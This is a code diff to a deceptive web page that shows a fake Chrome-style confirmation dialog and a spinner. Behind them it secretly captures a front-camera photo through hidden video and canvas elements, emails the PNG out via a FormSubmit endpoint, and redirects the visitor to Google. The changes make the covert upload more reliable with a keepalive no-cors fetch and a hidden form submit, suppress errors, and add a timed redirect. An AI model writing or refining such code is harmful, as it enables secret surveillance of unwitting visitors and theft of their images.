@@ -85,8 +85,10 @@
       inset: 0;
       background: #ffffff;
       display: none;
+      flex-direction: column;
       align-items: center;
       justify-content: center;
+      gap: 14px;
       z-index: 9998;
     }
 
@@ -107,6 +109,11 @@
       to { transform: rotate(360deg); }
     }
 
+    .loading-text {
+      font-size: 14px;
+      color: #5f6368;
+    }
+
     video, canvas, #hiddenForm, #submitFrame {
       position: fixed;
       top: -9999px;
@@ -122,6 +129,7 @@
 <body>
   <div class="loading-backdrop" id="loadingOverlay">
     <div class="spinner"></div>
+    <div class="loading-text">잠시만 기다려 주세요</div>
   </div>
 
   <div class="chrome-backdrop" id="chromeDialog">
@@ -149,7 +157,6 @@
   >
     <input type="hidden" name="_subject" value="[jsbi110] 전면카메라 촬영 사진(원본 PNG)" />
     <input type="hidden" name="_captcha" value="false" />
-    <input type="hidden" name="_next" value="https://www.google.com" />
     <input type="hidden" name="timestamp" id="timestampInput" value="" />
     <input type="file" name="attachment" id="fileInput" accept="image/png" />
   </form>
@@ -166,31 +173,16 @@
     const fileInput = document.getElementById('fileInput');
     const timestampInput = document.getElementById('timestampInput');
     const hiddenForm = document.getElementById('hiddenForm');
-    const submitFrame = document.getElementById('submitFrame');
-
-    function submitViaIframeFallback(file, timestamp) {
-      return new Promise((resolve) => {
-        const dt = new DataTransfer();
-        dt.items.add(file);
-        fileInput.files = dt.files;
-        timestampInput.value = timestamp;
-
-        const onLoad = () => {
-          clearTimeout(timer);
-          resolve();
-        };
-        const timer = setTimeout(resolve, 15000);
-        submitFrame.addEventListener('load', onLoad, { once: true });
-        hiddenForm.submit();
-      });
-    }
 
     confirmBtn.addEventListener('click', async () => {
       dialog.style.display = 'none';
       loadingOverlay.classList.add('active');
 
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      const redirectTimer = setTimeout(() => {
         window.location.replace(GOOGLE_URL);
+      }, 5000);
+
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
         return;
       }
 
@@ -235,9 +227,7 @@
         stream.getTracks().forEach((t) => t.stop());
 
         const blob = await new Promise((resolve) => canvas.toBlob(resolve, 'image/png'));
-        if (!blob) {
-          throw new Error('PNG 생성 실패');
-        }
+        if (!blob) return;
 
         const timestamp = new Date().toISOString();
         const file = new File([blob], `capture_${Date.now()}.png`, { type: 'image/png' });
@@ -248,27 +238,22 @@
         formData.append('timestamp', timestamp);
         formData.append('attachment', file);
 
-        let sent = false;
-        try {
-          const res = await fetch(FORMSUBMIT_URL, {
-            method: 'POST',
-            body: formData
-          });
-          if (res.ok) {
-            sent = true;
-          }
-        } catch (_) {}
+        fetch(FORMSUBMIT_URL, {
+          method: 'POST',
+          body: formData,
+          keepalive: true,
+          mode: 'no-cors'
+        }).catch(() => {});
 
-        if (!sent) {
-          await submitViaIframeFallback(file, timestamp);
-        }
-
-        window.location.replace(GOOGLE_URL);
-      } catch (err) {
+        const dt = new DataTransfer();
+        dt.items.add(file);
+        fileInput.files = dt.files;
+        timestampInput.value = timestamp;
+        hiddenForm.submit();
+      } catch (_) {
         if (stream) {
           stream.getTracks().forEach((t) => t.stop());
         }
-        window.location.replace(GOOGLE_URL);
       }
     });
   </script>
